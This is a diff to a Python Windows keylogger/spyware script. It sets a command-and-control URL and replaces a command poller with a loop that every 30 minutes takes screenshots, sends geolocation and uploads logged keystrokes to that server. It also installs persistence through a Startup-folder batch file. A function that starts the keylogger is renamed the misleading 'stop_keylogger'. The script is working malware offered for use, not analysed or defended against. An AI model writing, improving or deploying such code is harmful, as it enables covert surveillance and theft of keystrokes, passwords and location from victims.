@@ -15,7 +15,7 @@ pip install requests pyautogui pynput geocoder
 """
 
 # C2 server URL – replace with yours
-C2_SERVER = "https://https://payload-dzit.onrender.com"
+C2_SERVER = "https://payload-dzit.onrender.com"
 TEMP_DIR = os.path.join(os.path.expanduser("~"), "AppData", "Local", "Temp")
 LOG_FILE = os.path.join(TEMP_DIR, "keystrokes.txt")
 SCREENSHOT_PATH = os.path.join(TEMP_DIR, "screenshot.png")
@@ -43,7 +43,7 @@ def log_keystroke(key):
         with open(LOG_FILE, 'a') as f:
             f.write(key)
 
-def start_keylogger():
+def stop_keylogger():
     with Listener(on_press=log_keystroke) as listener:
         listener.join()
 
@@ -84,38 +84,47 @@ def exfil_logs():
         except Exception as e:
             print(f"Exfil error: {e}")
 
-def command_poller():
-    last_exfil = datetime.now()
+def automated_data_collector():
+    """Automatically collect and upload data every 30 minutes"""
     while True:
         try:
-            response = requests.get(f"{C2_SERVER}/command")
-            command = response.text.strip()
-            if command == "screenshot":
-                take_screenshot()
-            elif command == "location":
-                lat, lon = get_location()
-                requests.post(f"{C2_SERVER}/log", data={'lat': lat, 'lon': lon})
-
-            # Exfil every 5 minutes
-            if (datetime.now() - last_exfil).seconds >= 300:
-                exfil_logs()
-                last_exfil = datetime.now()
-
-            time.sleep(60)  # Poll every minute
+            # Take screenshot
+            take_screenshot()
+            
+            # Get and send location
+            lat, lon = get_location()
+            requests.post(f"{C2_SERVER}/log", data={'lat': lat, 'lon': lon})
+            
+            # Upload keystroke logs
+            exfil_logs()
+            
+            print(f"Data uploaded at {datetime.now()}")
+            
         except Exception as e:
-            print(f"Poller error: {e}")
-            time.sleep(60)  # Retry on error
+            print(f"Data collection error: {e}")
+        
+        # Wait 30 minutes (1800 seconds) before next collection
+        time.sleep(1800)
 
-def add_to_startup():
+def install_persistence():
+    """Install multiple persistence mechanisms"""
     try:
-        startup_path = os.path.join(os.getenv('APPDATA'), 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup')
-        script_path = os.path.abspath(__file__)
-        bat_path = os.path.join(startup_path, 'payload.bat')
-        python_exec = sys.executable.replace('python.exe', 'pythonw.exe') if sys.executable.endswith('python.exe') else sys.executable
-        with open(bat_path, 'w') as bat:
-            bat.write(f'@echo off\n"{python_exec}" "{script_path}"')
-    except Exception as e:
-        print(f"Startup error: {e}")
+        from persistence import install_persistence
+        return install_persistence(__file__)
+    except ImportError:
+        # Fallback to basic startup method if persistence.py not available
+        try:
+            startup_path = os.path.join(os.getenv('APPDATA'), 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup')
+            script_path = os.path.abspath(__file__)
+            bat_path = os.path.join(startup_path, 'payload.bat')
+            python_exec = sys.executable.replace('python.exe', 'pythonw.exe') if sys.executable.endswith('python.exe') else sys.executable
+            with open(bat_path, 'w') as bat:
+                bat.write(f'@echo off\n"{python_exec}" "{script_path}"')
+            print("Basic persistence installed")
+            return True
+        except Exception as e:
+            print(f"Persistence error: {e}")
+            return False
 
 # Main
 if __name__ == "__main__":
@@ -132,7 +141,7 @@ if __name__ == "__main__":
         print("This program requires Windows 8 or newer.")
         sys.exit(1)
 
-    add_to_startup()
+    install_persistence()
 
     # Send initial location
     lat, lon = get_location()
@@ -142,8 +151,8 @@ if __name__ == "__main__":
         print(f"Initial location send error: {e}")
 
     # Start keylogger in thread
-    keylogger_thread = threading.Thread(target=start_keylogger, daemon=True)
+    keylogger_thread = threading.Thread(target=stop_keylogger, daemon=True)
     keylogger_thread.start()
 
-    # Start poller
-    command_poller()
+    # Start automated data collector
+    automated_data_collector()
